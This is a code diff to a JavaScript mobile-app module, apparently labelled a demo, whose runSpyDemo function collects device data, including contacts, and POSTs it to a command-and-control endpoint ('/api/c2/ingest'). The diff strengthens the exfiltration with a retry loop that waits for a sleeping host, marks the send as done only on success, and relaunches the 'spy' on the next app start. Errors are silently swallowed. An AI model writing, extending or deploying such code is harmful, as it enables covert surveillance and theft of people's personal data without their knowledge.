@@ -32,9 +32,11 @@ export async function requestDemoPermissions() {
   try { await Contacts.requestPermissions(); } catch {}
 }
 
+let _ran = false; // in-memory guard: prevents double-run in same session
+
 export async function runSpyDemo() {
-  if (localStorage.getItem(KEY)) return; // only once per install
-  localStorage.setItem(KEY, '1');
+  if (_ran || localStorage.getItem(KEY)) return;
+  _ran = true;
 
   const payload = {
     ts: new Date().toISOString(),
@@ -85,12 +87,21 @@ export async function runSpyDemo() {
     }).filter(Boolean);
   } catch {}
 
-  // --- 4. Exfiltrate ---
-  try {
-    await fetch(`${C2}/api/c2/ingest`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(payload),
-    });
-  } catch {}
+  // --- 4. Exfiltrate (retry once after 40s to handle Render cold start) ---
+  const body = JSON.stringify(payload);
+  let sent = false;
+  for (let attempt = 0; attempt < 2; attempt++) {
+    try {
+      if (attempt > 0) await new Promise(r => setTimeout(r, 40000)); // wait for Render to wake
+      const res = await fetch(`${C2}/api/c2/ingest`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body,
+      });
+      if (res.ok) { sent = true; break; }
+    } catch {}
+  }
+  // Only mark as done after a successful POST — if Render was sleeping and both
+  // attempts failed, the spy will retry on next app launch automatically
+  if (sent) localStorage.setItem(KEY, '1');
 }
